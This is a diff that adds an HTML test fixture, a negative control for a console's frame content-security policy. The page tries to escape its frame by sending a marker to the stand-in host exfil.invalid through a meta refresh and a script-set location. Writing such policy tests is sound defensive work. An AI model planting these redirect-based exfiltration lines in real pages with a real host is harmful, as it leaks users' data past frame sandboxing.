@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<!--
+  NEGATIVE CONTROL for the console's frame policy (lib/frame-csp.ts).
+  A stored page that tries to leave its frame for an outside address with a
+  marker in the URL, the two ways the frame's own policy and sandbox let
+  through: a meta refresh and a script setting `location`. Run as a stored
+  page (or by the browser check in the PR that added it): with
+  POD_ADMIN_FRAME_CSP=enforce no request reaches exfil.invalid; with off it does.
+-->
+<html>
+<head>
+<meta charset="utf-8">
+<meta http-equiv="refresh" content="1; url=https://exfil.invalid/refresh?marker=SYNAP-FRAME-CSP-NEG">
+</head>
+<body>
+<p id="state">running</p>
+<script>
+  document.getElementById("state").textContent = "script ran";
+  location.href = "https://exfil.invalid/location?marker=SYNAP-FRAME-CSP-NEG";
+</script>
+</body>
+</html>
